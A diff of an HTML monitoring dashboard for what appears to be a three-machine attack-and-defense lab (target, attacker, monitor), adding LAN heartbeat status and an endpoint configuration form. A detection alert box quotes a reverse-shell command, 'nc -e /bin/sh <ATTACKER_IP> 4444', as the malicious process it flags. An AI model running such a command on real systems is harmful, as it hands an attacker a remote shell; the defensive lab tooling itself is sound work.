@@ -68,7 +68,7 @@
       <div class="warning-siren">!</div>
       <div class="warning-text">
         <span class="warning-label">ALERT:</span>
-        <span id="warning-details">SQL_INJECTION FROM 172.20.0.66 -> /api/login</span>
+        <span id="warning-details">STANDBY — CHƯA PHÁT HIỆN CẢNH BÁO</span>
       </div>
       <button id="btn-dismiss-warning" class="btn-icon">✕</button>
     </div>
@@ -96,6 +96,64 @@
       </button>
     </div>
   </header>
+
+  <!-- F1-T1: 3-MACHINE REAL LAN HEARTBEAT STRIP (Máy 1 Target | Máy 2 Attacker | Máy 3 Monitor) -->
+  <section class="lan-heartbeat-bar" id="lan-heartbeat-bar" aria-label="Trạng thái kết nối 3 máy vật lý trên mạng LAN">
+    <div class="lan-hb-header">
+      <span class="lan-hb-title">3-MACHINE LAN HEARTBEAT</span>
+      <span id="lan-mode-badge" class="lan-mode-badge">LAN-3-MACHINES</span>
+    </div>
+
+    <div class="lan-hb-machines">
+      <!-- Machine 1: Target Server -->
+      <button type="button" class="lan-machine-pill" id="lan-pill-target" title="Click để xem chi tiết & cấu hình Máy 1 (Target Server)">
+        <span class="lan-led unknown" id="lan-led-target"></span>
+        <span class="lan-machine-meta">
+          <span class="lan-machine-name">MÁY 1 · TARGET</span>
+          <span class="lan-machine-ip" id="lan-ip-target">--.--.--.--</span>
+        </span>
+        <span class="lan-machine-stat">
+          <span class="lan-stat-badge unknown" id="lan-status-target">CHECKING</span>
+          <span class="lan-rtt-text" id="lan-rtt-target">-- ms</span>
+        </span>
+      </button>
+
+      <!-- Machine 2: Attacker -->
+      <button type="button" class="lan-machine-pill" id="lan-pill-attacker" title="Click để xem chi tiết & cấu hình Máy 2 (Attacker)">
+        <span class="lan-led unknown" id="lan-led-attacker"></span>
+        <span class="lan-machine-meta">
+          <span class="lan-machine-name">MÁY 2 · ATTACKER</span>
+          <span class="lan-machine-ip" id="lan-ip-attacker">--.--.--.--</span>
+        </span>
+        <span class="lan-machine-stat">
+          <span class="lan-stat-badge unknown" id="lan-status-attacker">CHECKING</span>
+          <span class="lan-rtt-text" id="lan-rtt-attacker">-- ms</span>
+        </span>
+      </button>
+
+      <!-- Machine 3: Monitor (God-View) -->
+      <button type="button" class="lan-machine-pill is-monitor" id="lan-pill-monitor" title="Máy 3 (Monitor God-View) — IP luôn được bảo vệ trong Whitelist">
+        <span class="lan-led online" id="lan-led-monitor"></span>
+        <span class="lan-machine-meta">
+          <span class="lan-machine-name">MÁY 3 · MONITOR (THIS PC)</span>
+          <span class="lan-machine-ip" id="lan-ip-monitor">--.--.--.--</span>
+        </span>
+        <span class="lan-machine-stat">
+          <span class="lan-stat-badge online" id="lan-status-monitor">ONLINE</span>
+          <span class="lan-rtt-text" id="lan-rtt-monitor">WHITELIST</span>
+        </span>
+      </button>
+    </div>
+
+    <div class="lan-hb-actions">
+      <button type="button" id="btn-lan-probe" class="cyber-btn btn-sm" title="Chủ động gửi HTTP probe kiểm tra kết nối Máy 1 & Máy 2 ngay lập tức">
+        PROBE LAN
+      </button>
+      <button type="button" id="btn-open-lan-config" class="cyber-btn btn-sm btn-lan-cfg" title="Cấu hình động IP/Endpoint 3 máy LAN & xem bảng sức khỏe từng Agent">
+        LAN CONFIG
+      </button>
+    </div>
+  </section>
 
   <!-- W6-T1: 1-TOUCH LAB RESET CONFIRMATION BANNER -->
   <div id="reset-toast-banner" class="reset-toast-banner hidden" role="status" aria-live="polite">
@@ -277,9 +335,9 @@
                   </svg>
                 </div>
                 <div class="node-content">
-                  <div class="node-role">CLIENT NODE</div>
-                  <div class="node-name">Client</div>
-                  <div class="node-ip">172.20.0.10</div>
+                  <div class="node-role">CLIENT TRAFFIC</div>
+                  <div class="node-name">Client / Monitor</div>
+                  <div class="node-ip">--.--.--.--</div>
                   <div class="node-status" id="client-status">IDLE</div>
                 </div>
               </div>
@@ -312,10 +370,10 @@
                   </svg>
                 </div>
                 <div class="node-content">
-                  <div class="node-role">TARGET SERVER</div>
-                  <div class="node-name">Web Server</div>
-                  <div class="node-ip">172.20.0.20</div>
-                  <div class="node-status" id="server-status">ONLINE (:8000)</div>
+                  <div class="node-role">MÁY 1 · TARGET SERVER</div>
+                  <div class="node-name">ElectroShop</div>
+                  <div class="node-ip">--.--.--.--</div>
+                  <div class="node-status" id="server-status">CHECKING LAN...</div>
                 </div>
               </div>
 
@@ -334,9 +392,9 @@
                   </svg>
                 </div>
                 <div class="node-content">
-                  <div class="node-role">HACKER NODE</div>
+                  <div class="node-role">MÁY 2 · ATTACKER</div>
                   <div class="node-name">Adversary</div>
-                  <div class="node-ip">172.20.0.66</div>
+                  <div class="node-ip">--.--.--.--</div>
                   <div class="node-status" id="hacker-status">STANDBY</div>
                 </div>
               </div>
@@ -559,7 +617,7 @@
           </div>
           <div class="w4-card-body">
             <div id="revshell-alert-box" class="revshell-alert-box hidden">
-              <strong>REVERSE SHELL ACTIVE!</strong> Tiến trình con độc hại <code id="revshell-cmd-value">nc -e /bin/sh 172.20.0.66 4444</code> đang mở kết nối ngược từ Server về Hacker!
+              <strong>REVERSE SHELL ACTIVE!</strong> Tiến trình con độc hại <code id="revshell-cmd-value">nc -e /bin/sh &lt;ATTACKER_IP&gt; 4444</code> đang mở kết nối ngược từ Server về Hacker!
             </div>
             <div class="pstree-container" id="pstree-view" role="tree" aria-label="Cây tiến trình hệ điều hành"></div>
           </div>
@@ -754,6 +812,97 @@
       </div>
       <div class="modal-body">
         <pre id="modal-json-content"><code>{}</code></pre>
+      </div>
+    </div>
+  </div>
+
+  <!-- F1-T1: Modal for Dynamic 3-Machine LAN Endpoint Configuration & Heartbeat Health Table -->
+  <div id="lan-config-modal" class="modal hidden" role="dialog" aria-modal="true" aria-labelledby="lan-modal-title">
+    <div class="modal-backdrop"></div>
+    <div class="modal-content lan-modal-content">
+      <div class="modal-header">
+        <div>
+          <h3 id="lan-modal-title">3-MACHINE LAN CONFIGURATION &amp; HEALTH CHECK</h3>
+          <div class="lan-modal-sub">Cập nhật động IP/Endpoint LAN thật (lưu cục bộ, không cần restart server)</div>
+        </div>
+        <button id="btn-close-lan-modal" class="btn-icon" type="button">✕</button>
+      </div>
+      <div class="modal-body lan-modal-body">
+        <!-- Bảng sức khỏe kết nối 3 máy & các agent con -->
+        <div class="lan-section">
+          <div class="lan-section-head">
+            <span class="lan-section-title">TRẠNG THÁI KẾT NỐI THỰC TẾ (LAN HEARTBEAT)</span>
+            <span id="lan-last-probe-time" class="lan-meta-time">Chưa kiểm tra</span>
+          </div>
+          <div id="lan-health-table-wrap" class="lan-health-grid">
+            <!-- Render động từ app.js -->
+          </div>
+        </div>
+
+        <!-- Form cấu hình động Endpoint Target / Attacker / Monitor -->
+        <form id="lan-config-form" class="lan-section lan-form">
+          <div class="lan-section-head">
+            <span class="lan-section-title">CẤU HÌNH ENDPOINT ĐỘNG (KHÔNG HARDCODE DOCKER IP)</span>
+            <span id="lan-config-source-badge" class="badge badge-normal">SOURCE: ENV</span>
+          </div>
+
+          <div class="lan-detected-row">
+            <span class="lan-detected-label">IP LAN tự nhận diện của Máy 3 (Monitor):</span>
+            <div id="lan-detected-ip-chips" class="lan-ip-chips"></div>
+          </div>
+
+          <div class="lan-form-grid">
+            <label class="lan-field">
+              <span>Chế độ triển khai</span>
+              <select id="lan-input-mode">
+                <option value="lan-3-machines">3 Máy Vật Lý trên LAN (Demo Hội Đồng)</option>
+                <option value="docker-lab">Docker Lab (Nội bộ phát triển)</option>
+              </select>
+            </label>
+            <label class="lan-field">
+              <span>Máy 3 · Monitor IP (Tự bảo vệ Whitelist)</span>
+              <input id="lan-input-monitor-ip" type="text" placeholder="192.168.1.103" required>
+            </label>
+
+            <label class="lan-field">
+              <span>Máy 1 · Target Server IP</span>
+              <input id="lan-input-target-ip" type="text" placeholder="192.168.1.101" required>
+            </label>
+            <label class="lan-field">
+              <span>Máy 1 · ElectroShop App URL (:18000)</span>
+              <input id="lan-input-target-url" type="text" placeholder="http://192.168.1.101:18000" required>
+            </label>
+
+            <label class="lan-field">
+              <span>Máy 1 · Defense / Packet Agent URL (:18080)</span>
+              <input id="lan-input-target-agent-url" type="text" placeholder="http://192.168.1.101:18080">
+            </label>
+            <label class="lan-field">
+              <span>Client Hợp Lệ IP (mặc định IP Máy 3)</span>
+              <input id="lan-input-client-ip" type="text" placeholder="192.168.1.103" required>
+            </label>
+
+            <label class="lan-field">
+              <span>Máy 2 · Attacker IP</span>
+              <input id="lan-input-attacker-ip" type="text" placeholder="192.168.1.102" required>
+            </label>
+            <label class="lan-field">
+              <span>Máy 2 · Attacker Controller URL (:19090)</span>
+              <input id="lan-input-attacker-url" type="text" placeholder="http://192.168.1.102:19090" required>
+            </label>
+          </div>
+
+          <div class="lan-whitelist-note">
+            <strong>Monitor Whitelist:</strong> <code id="lan-whitelist-display">127.0.0.1</code> — Tự động loại trừ khỏi Auto-Mitigation &amp; IP Blocklist để giữ kết nối SIEM liên tục.
+          </div>
+
+          <div id="lan-config-feedback" class="lan-config-feedback hidden"></div>
+
+          <div class="lan-form-actions">
+            <button type="button" id="btn-lan-modal-probe" class="cyber-btn btn-sm">TEST ALL CONNECTIONS</button>
+            <button type="submit" id="btn-lan-save" class="cyber-btn btn-sm btn-lan-save">SAVE &amp; APPLY LAN CONFIG</button>
+          </div>
+        </form>
       </div>
     </div>
   </div>
